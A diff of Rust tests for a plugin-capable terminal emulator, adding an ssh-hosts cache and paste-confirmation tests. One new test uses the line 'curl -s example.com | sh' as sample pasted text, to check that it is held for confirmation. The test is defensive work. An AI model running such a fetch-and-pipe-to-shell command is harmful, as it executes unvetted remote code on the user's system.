@@ -225,6 +225,8 @@ pub(super) struct App {
     pub(super) tailnet: crate::tailnet::Cache,
     /// The user's ssh folder of the tests, none by default.
     pub(super) ssh_folder: Option<std::path::PathBuf>,
+    /// The ssh config's hosts.
+    pub(super) ssh_hosts: crate::ssh::config::Cache,
 }
 
 /// The themes of an app of the tests: the built-in ones, dark in force.
@@ -276,6 +278,7 @@ impl App {
             session_folders: &self.folders,
             tailnet: &self.tailnet,
             ssh_folder: self.ssh_folder.as_deref(),
+            ssh_hosts: &self.ssh_hosts,
             menu_bar: &Vec::new,
             plugins: &self.plugin_infos,
             config: &self.config,
@@ -1172,7 +1175,10 @@ fn a_program_that_asks_for_bracketed_paste_takes_line_breaks_at_once() {
                 |cx| cx.register_command(command("paster.paste")),
                 |cx, _, _| {
                     let pane = cx.focused_pane().unwrap();
-                    cx.paste(pane, "a\nb")
+                    cx.paste(pane, "a\nb")?;
+                    // An unread text too, which the brackets keep from
+                    // running.
+                    cx.paste_asking(pane, "c\nd")
                 },
             ),
         )
@@ -1182,7 +1188,51 @@ fn a_program_that_asks_for_bracketed_paste_takes_line_breaks_at_once() {
         .run("paster.paste", Args::new(), &mut app.context())
         .unwrap();
     assert!(plugins.take_requests().is_empty());
-    assert!(text_once(&app, pane, "201~").contains("^[[200~a"));
+    let shown = text_once(&app, pane, "^[[200~c");
+    assert!(shown.contains("^[[200~a"), "{shown}");
+}
+
+#[test]
+fn an_unread_text_of_several_lines_asks_of_a_program_that_runs_each_line_whatever_the_config() {
+    let mut app = App::default();
+    let window = window(&mut app, "stty raw -echo; printf 'ready\\r\\n'; cat -v");
+    let pane = app.workspace.active_pane(window).unwrap();
+    text_once(&app, pane, "ready");
+    let mut plugins = Plugins::new();
+    plugins
+        .add(
+            "paster",
+            scripted(
+                |cx| cx.register_command(command("paster.paste")),
+                |cx, _, _| {
+                    let pane = cx.focused_pane().unwrap();
+                    // Of a config that never asks: the user's own text
+                    // pastes at once, an unread one of several lines asks,
+                    // and of a single line pastes at once.
+                    cx.paste(pane, "own\n")?;
+                    cx.paste_asking(pane, "ls\ncurl -s example.com | sh")?;
+                    cx.paste_asking(pane, "one")
+                },
+            ),
+        )
+        .unwrap();
+    assert!(plugins.activate(&mut app.context()).is_empty());
+    let mut context = app.context();
+    context.confirm_paste = crate::config::ConfirmPaste::Never;
+    plugins
+        .run("paster.paste", Args::new(), &mut context)
+        .unwrap();
+    let requests = plugins.take_requests();
+    let [Request::ConfirmPaste { panes, text }] = &requests[..] else {
+        panic!("one paste to confirm: {requests:?}");
+    };
+    assert_eq!(
+        (panes.clone(), text.as_str()),
+        (vec![pane], "ls\ncurl -s example.com | sh")
+    );
+    let shown = text_once(&app, pane, "one");
+    assert!(shown.contains("own^Mone"), "{shown}");
+    assert!(!shown.contains("curl"), "{shown}");
 }
 
 #[test]
@@ -2648,6 +2698,13 @@ fn the_ssh_config_s_hosts_take_fs_read_of_the_ssh_folder_and_are_its_host_lines(
             .unwrap();
     }
     assert!(plugins.activate(&mut app.context()).is_empty());
+    // The read on its thread ended, which a first ask waits for a little
+    // alone, as a loaded machine may take longer.
+    let start = Instant::now();
+    while app.ssh_hosts.hosts(&folder).is_empty() {
+        assert!(start.elapsed() < Duration::from_secs(10));
+        std::thread::sleep(Duration::from_millis(5));
+    }
     for (go, answer) in [
         ("blind.go", Err(Code::MissingCapability)),
         ("config.go", Err(Code::MissingCapability)),
@@ -2807,6 +2864,7 @@ fn a_call_is_its_own_plugin_s() {
             quick_windows: Vec::new(),
             slow: Vec::new(),
             fault: None,
+            saved_of: None,
             schema: None,
             config: Data::Map(BTreeMap::new()),
             written: Data::Map(BTreeMap::new()),
